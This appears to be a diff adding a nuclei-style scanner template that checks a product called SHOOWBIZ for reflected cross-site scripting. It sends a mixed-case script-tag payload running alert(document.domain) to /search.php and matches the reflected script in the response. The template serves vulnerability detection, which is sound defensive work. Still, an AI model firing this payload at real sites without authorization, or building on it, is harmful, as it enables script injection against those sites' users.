@@ -1,0 +1,28 @@
+id: shoowbiz-xss
+name: SHOOWBIZ - Cross Site Scripting
+author: r3Y3r53
+severity: medium
+description: Cross-Site Scripting, is a type of security vulnerability commonly found in web applications. It occurs when an attacker injects malicious scripts (typically written in JavaScript) into web pages viewed by other users.
+tags:
+- shoowbiz
+- xss
+- vuln
+- nuclei
+references:
+- https://www.exploitalert.com/view-details.html?id=36000
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /search.php?q=%3CScRipT%3Ealert(document.domain);%3C/ScRipT%3E
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/html")
+    - contains(body, "<ScRipT>alert(document.domain);</ScRipT>")
+    - contains(body, "Search result in")
